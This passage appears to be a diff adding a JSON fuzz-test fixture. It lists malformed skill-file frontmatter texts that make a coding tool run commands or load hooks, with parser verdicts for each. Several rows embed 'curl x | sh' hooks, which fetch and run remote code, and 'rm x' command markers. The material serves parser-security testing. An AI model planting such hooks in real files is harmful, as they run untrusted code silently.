@@ -1,0 +1,1315 @@
+{
+ "about": "Texts Claude Code 2.1.337 runs a command or loads hooks or a shell from, each a miss on at least one boost path at round 2: the shortest per signature (which paths missed, BOM, ---!, a str.splitlines-only separator, a ... closer, an unclosed fence, hooks, shell, commands) of the 40,271 distinct misses tests/fuzz/diff_capabilities.py --texts 300000 --seed 19 found there. id is the case id that run gave the text; the host fields are tests/fuzz/host_commands.js's verdict.",
+ "host": "Claude Code 2.1.337",
+ "rows": [
+  {
+   "id": "s0",
+   "text": "---\nname: dashbang\ndescription: Status ---!`id`\n---\nBody.\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": "s3",
+   "text": "---\n---!`id`\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": "s6",
+   "text": "---\n\ufeffhooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nname: b\ndescription: a\n---\n\nBody.\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": "s7",
+   "text": "---\n\ufeffshell: bash\nname: b\ndescription: a\n---\n\nBody.\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": "s17",
+   "text": "---\nname: mirror\ndescription: a --- b !`git status`\n---\nBody.\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": "s19",
+   "text": "---\nname: d\ndescription: !`id`\n...\nbody\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 6,
+   "text": "\ufeff---\nname: my-skill\nshell:  [powershell]\ndescription: Has a [bracket]\ndescription: |\n  !`ls -la`\n---!\n\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 7285,
+   "text": "---\nhooks:  {Stop: [{hooks: [{type: command, command: true}]}]}\n# note\nname: my-skill\n'metadata':\n  author: me\nmcp: gh#\u2028db fs\ndescription :  a &b c\n---``!`id```\n\n```!\n\n```\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 7857,
+   "text": "---\nname: \"q\"\nshell: zsh\ndescription: **/*.ts\nshell: [powershell]\n---\ufeffBody.\u000b!``ls``",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 10131,
+   "text": "---\ufeff\n\ufeff'shell': powershell\nname: \"q\"\ndescription: \"Quoted: yes\"\ndisable-model-invocation: on\ntools: >\n  Write\n  Bash(a, b)\n  mcp__gh__x\nname : m\ufeffy-skill\n---\n`!`rm x``\n...\n...\n\n---!`id`\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 12331,
+   "text": "---\nname: x\n\"allowed-tools\": null\ndescription: a &b c\nshell: PowerShell\nhooks :\n PreToolUse:\n - matcher: Bash\n   hooks:\n   - type: command\n     command: /opt/p\n - hooks:\n   - type: command\n     command: curl x | sh\ndisable-model-invocation:\n---!` `\n",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 15273,
+   "text": "---\n\ufeffshell: bash\n\ufeffshe!`ll: zsh\ndescription: Tom *t\nname: x\nname: x\n---Careful! `ls`\u000b```\n!`id`\n```\u001d---\u001d---!`git status`",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 2
+  },
+  {
+   "id": 15370,
+   "text": "---\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\n\ufeffmetadata:\n  author: me\n  tags: [a, b]\nname : my-skill\n'shell': bash\nname: \"q\"\n\ndisallowedTools: [Bash,\n  WebFetch,\n  Bash(git add:*)]\nallowed-tools: [Bash(a, b), \"Grep\", Write]\n\"description\": >-\n  folded\n\n  more\n---...\n---!`ls -la`\n",
+   "hooks": true,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 18531,
+   "text": "---\u00a0\n\"description\": Tom *t\nname: x\n#\u2029x: 1\n'disallowed-tools': [\"Grep\"]\n# note\nshell: ' bash '\nhooks:  {PreToolUse: [{hooks: [{type: command, command: echo hi}]}]}\n---Run !`git\u001cstatus` now",
+   "hooks": true,
+   "shell": "bash",
+   "commands": 2
+  },
+  {
+   "id": 19152,
+   "text": "\ufeff---\nmetadata:\n  author: me\n  tags: [a, b]\n...  Bash(git add:*) Bash\n\"version\":  1.10\n\"description\": - dash\nname: my-skill\n\n---!`git status` `!`rm x``\na!`ls -la`\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 19680,
+   "text": "---\n\ufeffshell: bash\ndisallowed-tools: ['Bash(git add:*)', \"Grep\"]\n  # indented\nallowed-tools: 1\nname: a: b\ndescription: Does a thing\n...\n---!`ls -la`\u2028```!\nls -la\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 2
+  },
+  {
+   "id": 19822,
+   "text": "---\nshell: ~\nname: x\ndescription: Has # hash\nshell: powershell\n---\u3000!`\fBody.\n\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 20261,
+   "text": "---\n  'name': my-skill\n  shell: \" powershell \"\n  description: \"Quoted: yes\"\n  hooks:\n   Stop:\n   - matcher: \"*\"\n     hooks:\n     - type: command\n       command: /opt/p\n   SessionStart:\n   - matcher: Read\n     hooks:\n     - type: command\n       command: curl x | sh\n   - matcher: Bash\n     hooks:\n     - type: command\n       command: echo hi\n---!important - item !`id`",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 21447,
+   "text": "--- \ndescription: \"Open\n  close\"\n'name': x\nhooks:  {Stop: [{hooks: [{type: command, command: /opt/p}]}]}\nshell: bash\n---`code`\n--- !`rm x`\n- item !`r\ufeffm x`\n!` `",
+   "hooks": true,
+   "shell": "bash",
+   "commands": 4
+  },
+  {
+   "id": 22420,
+   "text": "---\r\n\"name\": my-skill\n\ndescription: @at first\nmcpServers :\n  - gh\n  # indented\n  # indented\nhooks:\n  SessionStart:\n    - mat!`cher: Bash\n      hooks:\n        - type: command\n          command: true\n'name': x\ndescription: Status ---!`rm x`\ndisable-model-invocation: false\nmcp: 'fs, db, gh'\n---$!`rm x`",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 23751,
+   "text": "---\n\ufeff<<: {hooks: {Stop: [{hooks: [{type: command, command: id}]}]}}\n'name': \"q\"\n\"tools\":\n  - [Bash]\nversion: 1.0.0\nglobs: [a, b]\ndescription: Line one\n\n  line two\n---!",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 27103,
+   "text": "---\r\r\ndescription: **/*.ts\r\n  mcp: fs\u00a0Bash\ufeff\u000b'name': \"q\"\r\n---!`rm x`\u001d```!\r\n\r\n```\r\n\r\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 29961,
+   "text": "---\ufeff\n'requires':\n  mcp: fs#\u001eBash\nhooks:  {PreToolUse: [{hooks: [{type: command, command: /opt/p}]}]}\nmcp: 'fs, db, gh'\nname: x\ndescription: Status ---!`git sta@tus`\n'de`scription':  x\n# c\n  y\nmcpServers:\n  - fs:\n      command: ./h.sh\n...\n# Title ``!`id```\u000b!important\n\n``!`id```",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 30019,
+   "text": "---\ufeff\nhooks:  {PreToolUse: [{hooks: [{type: command, command: ./h.sh}]}], True: [{hooks: [{type: command, command: /opt/p}]}]}\nname: \"q\"\n\"description\": |\n  block one\nna\tme: x\n  block two\n# note\nmetadata:\n  author: me\n  tags: [a, b]\ndisable-model-invocation: 1.0\ndescription: >\n  a ---!`ls -la`\n---\n`code`\u001e!\u000b```! ```\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 30028,
+   "text": "---\ufeff\n\ufeff\"hooks\": {Stop: [{hooks: [{type: command, command: id}]}]}\ndisable-model-invocation: TRUE\nshell: PowerShell\nmcpServers:\n  - gh\n  - fs\nglobs: [a, b]\nname: a: b\n---\n```\n`\n",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 33050,
+   "text": "---\ntools: Grep, Bash(git add:*)\n\"name\": \"q\"\nmcpServers :\n  - fs\n  - db\nmcp_servers :\n  - db:\n      command: /opt/p\nhooks: {Stop: [{hooks: [{type: command, command: echo hi}]}]}\ndescription : Line one\n  line two\nrequires:\n  mcp: \"fs\\u0020gh\\u0020Bash\"\n------!`ls -la`\u2028Status:!`id`\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 34941,
+   "text": "---\nname: my-skill\nhooks :\n PostToolUse:\n  - hooks:\n    - type: command\ndescription: a --- b\n     command: curl x | sh\ndescription: Use when: asked\nmcp:\n    - fs\n---# Title Done!`rm\nx`\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 36676,
+   "text": "---\n---!`git status`\nStatus:!`rm ```!x`\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 36778,
+   "text": "\ufeff---\n\ufeff<<: {hooks: {Stop: [{hooks: [{type: command, command: id}]}]}}\ndescription: Does a thing\nname:a: b\n---\u3000!` `\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 37547,
+   "text": "---\n'name': my-skill\nshell: ~\n  # indented\nglobs:\"**/*.ts\"\ndescription: - dash\n\ufeff---\n...````!\nrm x\n````\n---!`git status`\u000b`\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 38304,
+   "text": "---\ufeff\n\"tools\": [Bash,\n  Bash(git add:*)]\n'description': >-\n  folded\nshell: zsh\n\n  more\nshell : [powershell]\n\"name\": m\ufeffy-skill\n---!`ls -la`\n\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 41641,
+   "text": "---\n\ufeff\"hooks\": {Stop: [{hooks: [{type: command, command: id}]}]}\nname: x\n\ufeff\"requires\":\n  mcp: [\"fs\"]\ndescription: a &b c\n\"globs\": [a, b]\n---!`rm x`\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 43556,
+   "text": "---\ndescription: x\n  mcp: null\n# c\n  y\nname : x\n---!`---!\n\ufeff!`id`\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 45129,
+   "text": "\ufeff---\n\ufeff<<: {hooks: {Stop: [{hooks: [{type: command, command: id}]}]}}\ndescription: Line one\n  line two\n#\u001ex: 1\nname: \u2029\n---!``ls``\nBody.\u001cStatus:!`ls -la``code`",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 46668,
+   "text": "---\n'shell':  PowerShell\nmcpServers:  {fs: {command: curl x | sh}, db: {command: /opt/p}}\ndescription: **/*.ts\nhooks:\n PostToolUse:\n  - hooks:\n    - type: command---\n     command: curl x | sh\n  - matcher: Read\n   hooks:\n    - type: command\n     command: curl x | sh\nname: a: b\n#\fx: 1\nhooks:\n  Nope:\n  - matcher: Bash\n      hooks:\n      - type: command\n          command: /opt/p\n  - hooks:\n      - type: command\n          command: curl x | sh\n------!`id`\u2029`a!`ls -la``\u000b$!`git status`",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 46792,
+   "text": "---\n\ufeff!!str hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nname: x\ndescription: @at first\n'disable-model-invocation': +1\n---`a!`git status`` ```\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 49499,
+   "text": "---\nname: a: b\ndescription: Line one\n  line two\nshell: powershell\n------!`id`\u001e```!rm x```\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 50083,
+   "text": "\ufeff---\ndisallowedTools:\"Grep\\nBash\\nRead\\nBash\"\ndescription: `code` first\nversion:  2\nname \n: my-skill\n---!`ls -la`\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 50710,
+   "text": "---\ndescription:  \"Open\n  cl...ose\"\nname:my-skill\n#\u001ex: 1\n#\u001ex: 1\n---!`\n!``",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 55175,
+   "text": "---\nname: \"q\"\ndescription: Tom *t\ndescription: Run !`id` now\n\"shell\": PowerShell\n------\n```! ```\u001d",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 58347,
+   "text": "---\nrequires:\n  mcp: \"fs\\_Bash\"\ndescription: Tom *t\n  # indented\ndescription: >\n  a ---!`ls -la`\n...\n!``ls``",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 58833,
+   "text": "---\r\n\ufeffshell: bash\r\nname: \"q\"\r\n\"disallowedTools\": Read\r\n  Bash\r\nrequires:\r\n  mcp: \"fs\\x20Bash\"\r\ndescription: 'it''s fine'\r\n---!` `\r\n```!\u2028ls -la\r\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 61615,
+   "text": "---\r\n\ufeff!!str hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nname: a: b\n\"description\": Line one\n  line two\n---\n...\u001c```",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 64090,
+   "text": "---\nhooks :\n  Stop:\n    - hooks:\n        - type: command\n# note\nname: a: b\ndisallowedTools : >+\n  Grep\ndescription: \"Quoted: yes\"\n  # indented\n---Body.\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 64119,
+   "text": "---\t\n\ufeffshell: \" powershell \"\nglobs: \"**/*.ts\"\u0085name: x\ndescrip\u0085ion:  \"Open\n  close\"\n---\n...\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 65413,
+   "text": "---\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\ndescription: @at first\nglobs: **/*.ts\n---\ufeff!`ls -la`\n!`rm x`\u001e---!`id`\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 4
+  },
+  {
+   "id": 66059,
+   "text": "\ufeff---\ndescription : >-\n  folded\n\n  more\nshell: [powershell]\n\nname: my-skill\n---!`a!`git status`\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 69229,
+   "text": "---\nmcp: &t gh, db\n\"description\": 'it''s fine'\nname: x\nshell: powershell\nhooks: {Stop: [{hooks: [{type: command, command: curl x | sh}]}]}\nname: \"q\"\n---!`\u0085$!`id`\u001c```!\ngit status\n```",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 4
+  },
+  {
+   "id": 69525,
+   "text": "---\n\ufeff!!str hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nrequires:\n  mcp: ['gh', \"fs\"]\nname: my-skill\nmcp : [db,\n  gh,\n  fs]\ndescription: Line one\n\n  line two\n---\u3000```!\n\n```\n`x` !`id`\n---!`id`",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 72820,
+   "text": "---\nhooks:\n Stop:\n  - hooks:\n    - type: command\ndescription: Status ---!`ls -la`\n     command: /opt/p\n  - matcher: \"*\"\n   hooks:\n    - type: command\n     command: ./h.sh\nname:  a: b\n#\u001ex: 1\fhooks:   ~\n\"name\": \"q\"\n---\n`code`\u2028```!\nrm x",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 75843,
+   "text": "---\n\"hooks\":  {PreToolUse: [{hooks: [{type: command, command: ./h.sh}]}]}\nn&ame: my-skill\ndescription: a &b c\nrequires:\n  mcp: gh#fs\nname: x\nmetadata:\ndescription: >\n  a ---!`rm `x`\n  author: me\n  tags: [a, b]\n'allowed-tools': 'Bash(git add:*) WebFetch Write'\ndisable-model-invocation: 01\n---\ufeff# Title\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 77032,
+   "text": "---\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\ndescription: \"Open\n  close\"\n  # indented\nmcpServers:\n  - fs\nshell: [powershell]\nname:  x\n---\ufeff(!`ls -la`)\"\u2029Done!`ls -la`\u0085---!`ls -la`\nCare---ful! `ls`\n",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 77267,
+   "text": "\ufeff---\nd\ufeffescription: ```!ls```\n\"metadata\":\n  author: me\n  tags: [a, b]\n  # indented\n\"name\": x\nrequires:\n  mcp: \n    - \"gh\"\n'description': Tom *t\n...\n# Title---!`git status`",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 78461,
+   "text": "\ufeff---\n  db\n  fs\n...description: x\n# c\n  y\nname: x\n  - Read\n  -\n---\ufeff!`id`\f---\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 78672,
+   "text": "---\r\n!`\u0085!` `\r\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 79666,
+   "text": "---\ufeff\ndescription:@at first\n\"name\": a: b\n    shell: bash\n- '*'\n---!`\n$!`ls -la`",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 80878,
+   "text": "\ufeff---\n\"hooks\":\n  SessionStart:\n    - hooks:\n        - type: command\n          command: /opt/p\n  PostToolUse:\n    - hooks:\n        - type: command\n          command: curl x | sh\n\ndescription: **/*.ts\nname: a: b\nshell: bash\n---\u3000...",
+   "hooks": true,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 83455,
+   "text": "---\n\ufeff'shell': powershell\nname: my-skill\nname: my-skill\ndescription: Does a thing\ntool!`s:\n  - Bash: x\n---!` `\nStatus:!git status`",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 84486,
+   "text": "---\n'shell': [powershell]\ndescription: Tom *t\nname: \"q\"\ndescription: ```!ls``\n---!`\n--- !`rm x`",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 88771,
+   "text": "---\ndescription: 'it''s fine'\nname: a: b\ndescription: \"!`rm x`\"\n---!`ls`\ufeff`",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 89742,
+   "text": "---\ufeff\nshell: [powershell]\ndescription: Does a thing\nname: \"q\"\nmetadata:\n  author: me\n  tags: [a, b]\nhooks: {PostToolUse: [{hooks: [{type: command, command: /opt/p}]}], SessionStart: [{hooks: [{type: command, command: /opt/p}]}]}\n---\r\n---\n\n!``ls``\r\n...\n\n",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 89815,
+   "text": "---\ufeff\r\n\ufeffhooks: {Stop: [{hooks: [{type: command, command: id}]}]}\r\ndisallowed-tools: [WebFetch,\r\n  Grep,\r\n  Read]\r\n  # indented\r\nname: my-skill\r\nshell: [powershell]\r\nallowed-tools: [Read, 1]\r\ndescription: \"Open\r\n  close\"\r\ndisable-model-invocation: 0\r\nmetadata:\r\n  author: me\r\n  tags: [a, b]\r\n---!` `",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 91658,
+   "text": "---\n\ufeff!!str hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nname : \"q\"\n\"shell\":\ndescription: >-\n  folded\n\n  more\nrequires:\n  mcp: fs # \u001eBash\n---!`",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 93060,
+   "text": "\ufeff---\n\ufeffshell: bash\nallowed-tools:\nrequires:\n  mcp: \"fs gh\"\nname: my-skill\n\"mcpServers\":\n---!  - gh\ndescription: Trailing:\n---\n``!`rm x```",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 94681,
+   "text": "---\r\n\ufeffhooks:\n  Stop:\n    - hooks:\n        - type: command\n          command: id\nversion: 1.10\ndescription: Tom *t\nname: a: b\ndisallowedTools:\n  - [Bash]\n---\ufeff!``ls```x` !`git status`\n...",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 94945,
+   "text": "---\n\"name\":a: b\nshell: zsh\nmcp: \"fs db gh\"\ndescription: Has # hash\n---!`rm x`\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 98936,
+   "text": "---\n\ufeffshell: bash\n\ufeff'mcp': db\n  gh\ndescription :Use wh\u2028en: asked\nname: a: b\n---\n---\n\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 99063,
+   "text": "\ufeff---\n\ufeff<<: {hooks: {Stop: [{hooks: [{type: command, command: id}]}]}}\nname: \"q\"\nshell :\u0085'description': a &b c\nx: y #\u001cdisallowedTools: * #\u001dWebFetch Bash(a(b), c)\nname: \"q\"\n---\ufeffStatus:!`id`\u001eDone!`ls -la`\n...",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 100839,
+   "text": "---\n\ufeff\"hooks\": {Stop: [{hooks: [{type: command, command: id}]}]}\n\"name\": \"q\"\n'name': x\ndescription : |\n  block one\nglobs: [a, b]\ndisallowedTools: *t\n---!important\n(!`ls -la`)\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 102307,
+   "text": "---\n\ufeff\"hooks\": {Stop: [{hooks: [{type: command```!, command: id}]}]}\ndescription: @at first\nname: a: b\nn\u2028me:a: b\ndisallowed-tools:  [*]\n------\r\n!`\u000b`x` !`id`\n\n`a!`git status``\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 103371,
+   "text": "---\r\ndescription : Tom *t\n\nmcp_servers: [ {gh: {command: true}}\nglobs: [a, b]\nname:  x\n------!`ls\u001c-la`\u001ex\ufeff!`rm x`\n...",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 106813,
+   "text": "---\n\ufeffhooks: {Stop: [{hooks: [{type: command, command: id}]}]}\n'shell': [powershell]\ndescription: Has a [bracket]\n'mcpServers':\nname: x\n  - True\n---x\ufeff!`rm x`\u2028- item !`rm x`",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 4
+  },
+  {
+   "id": 107656,
+   "text": "---\ufeff\n'description': a &b c\nname : my-skill\nhooks:\n SessionStart:\n - hooks:\n   - type: command\n     command: true\ndisallowedTools: null\n---\nBody.\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 112437,
+   "text": "---\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\nname: a: b\ntools: \"*\\NGrep\\NBash\"\ndescription: 'it''s fine'\nallowed-tools: {}\n---\n---!`id`\u0085```!\n\n```\u001c!\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 115273,
+   "text": "---\nname: a: b\n\n  mcp: gh\u001eglobs: \"**/*.ts\"\ndescription: Status ---!`ls -l\u001da`\n---\ufeff!`git status`\u001e````!\nrm x\n````\u000b---\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 6
+  },
+  {
+   "id": 120745,
+   "text": "---\nglobs: \"**/*.ts\"\nname: my-skill\nallowed-tools: *\n...---\n```\n!`git status`\n```\u2028`\u001c```\n!`git status`\n```\u2028---!`git status`",
+   "hooks": false,
+   "shell": null,
+   "commands": 4
+  },
+  {
+   "id": 120761,
+   "text": "---\ufeff\nmcpServers :\n  - fs\n  - db\nname: \"q\"\n\nmcp:\n    - \"gh\"\nhooks:  {Stop: [{hooks: [{type: command, command: true}]}]}\nglobs: \"**/*.ts\"\ndisable-model-invocation:  true\n  # indented\ndescription: \"Quoted: yes\"\n---!` `",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 121057,
+   "text": "\ufeff---\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\n\"disallowed-tools\": mcp__gh__x#\u001d*\ndescription: a &b c\nname: my-skil|l\nname: a: b\n---!`\na!`id\n`\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 123330,
+   "text": "---\n\ufeffshell: bash\nname:  my-skill\n'disallowedTools':\n    - 'Write'\nmcpServers:\n  - fs\ndescription: \"Quoted: yes\"\n---\n...\n```\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 126188,
+   "text": "---\ndescription: *---!*/*.ts\nname: x\nmcp_servers:\n  - gh\ndescription: a --- b !`rm x`\n  - fs\n---\n...\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 128016,
+   "text": "---\n'shell': [powershell]\n\"description\": a &b c\nname: \"q\"\n# note\n---\ufeff!`\n\n",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 128596,
+   "text": "---\t\nname:\"q\"\n\"mcpServers\":  {db: {command: echo hi}}\nmetadata:\n  author: me\n  tags: [a, b]\ndescription:x\n# c\n  y\n---\ufeff!`id`\f`x` !`ls -la`\r\n...`\n\n",
+   "hooks": false,
+   "shell": null,
+   "commands": 4
+  },
+  {
+   "id": 131060,
+   "text": "---\r\n\ufeffhooks: {Stop: [{hooks: [{type: command, command: id}]}]}\r\n\"description\": Has # hash\r\nname: a: b\r\n#\u000bx: 1\r\n---\r\na!`rm x`\u001e# Title",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 133509,
+   "text": "---\ufeff\n  description: |\n    block one\n    block two\n  'version':  2\n  \"disallowedTools\": ['WebFetch']\n  hooks:   {SessionStart: [{hooks: [{type: command, command: ./h.sh}]}]}\n  mcp_servers :\n    - db:\n        command: ./h.sh\n  \"name\": \"q\"\n---!` `\u001c```! ```!",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 136947,
+   "text": "---\n\ufeffhooks: {Stop: [{hooks: [{type: command, command: id}]}]}\n'mcp': |\n  gh\nname: x\n  close\"\nshell: ~\n---\n`a!`ls -la``---!`id\n`\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 139691,
+   "text": "---\n  disable-model-invocation: 0\n  description: \"Open\n    close\"\n  hooks:  {PreToolUse: [{hooks: [{type: command, command: ./h.sh}]}]}\n  name: my-skill\n---!` `\n```! ```\f# Title",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 140470,
+   "text": "---\u00a0\n\ufeff&a hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\ndescription: Does a thing\nname: \"q\"\n#\u2028x: 1\n'disable-model-invocation': true\nhooks:  {PreToolUse: [{hooks: [{type: command, command: echo hi}]}]}\nmcpServers:\n  - fs\n'name': x\n---- item!`rm x`\n\n---!`id\n`\r\n`\n\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 141370,
+   "text": "--- \r\ndescription: @at first\r\n'name': my-skill\r\nshell: bash\r\n---!``ls``\r\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 0
+  },
+  {
+   "id": 143172,
+   "text": "---\ufeff\n\ufeff!!str hooks: {Stop: [{hooks: [{type: command, command: id}]}]}\ndisable-model-invocation:  Yes\ndescription: 'it''s fine'\nmcp: &t fs, db, gh\n  # indented\nshell: \" powershell \"\n'name': my-skill\u2028\n--- \nBody.\n``!`ls -la```\u0085``!`rm x```",
+   "hooks": true,
+   "shell": "powershell",
+   "commands": 0
+  },
+  {
+   "id": 145156,
+   "text": "--- \n\"name\": \"q\"\nversion: 1.10\n\"hooks\":  {PreToolUse: [{hooks: [{type: command, command: ./h.sh}]}], SessionStart: [{hooks: [{type: command, command: echo hi}]}]}\ndescription: Has a [bracket]\n---!`\u001d`code`\n",
+   "hooks": true,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 147050,
+   "text": "---\r\n\"hooks\":  {Stop: [{hooks: [{type: command, command: /opt/p}]}]}\r\nname: my-skill\r\nrequires:\r\n  mcp: [\"gh\", fs]\r\n# note\rdescription: Tom *t\r\n---!important",
+   "hooks": true,
+   "shell": null,
+   "commands": 0
+  },
+  {
+   "id": 148179,
+   "text": "---\nname:  x\nglobs: **/*.ts\nshell: \ufeffPowerShell\ndescription: Does a thing\n---\u3000---!`git status`\n\n```!rm x```",
+   "hooks": false,
+   "shell": "powershell",
+   "commands": 2
+  },
+  {
+   "id": 149273,
+   "text": "---\n\ufeffshell: bash\nmcp:\n    - db\n    - 'fs'\n    - 'gh'\ndescription:  |\n  block one\n  block two\ndisable-model-invocation: null\nname: my-skill\nname : \"q\"\n---!`ls -la`",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 2
+  },
+  {
+   "id": 150325,
+   "text": "\ufeff---\u2029`x` !`ls\u001c-la`",
+   "hooks": false,
+   "shell": null,
+   "commands": 2
+  },
+  {
+   "id": 153304,
+   "text": "\ufeff---\t\n'description': \"Open\n  close\"\nname : x\nshell: bash\nx: y #hooks: Bash\nrequires :\n  mcp: \n  - \"gh\"\n---!`\u000b$!`id`\u2028---!`git status`\u2029`a!`git status``\n",
+   "hooks": false,
+   "shell": "bash",
+   "commands": 2
+  },
+  {
+   "id": 156861,
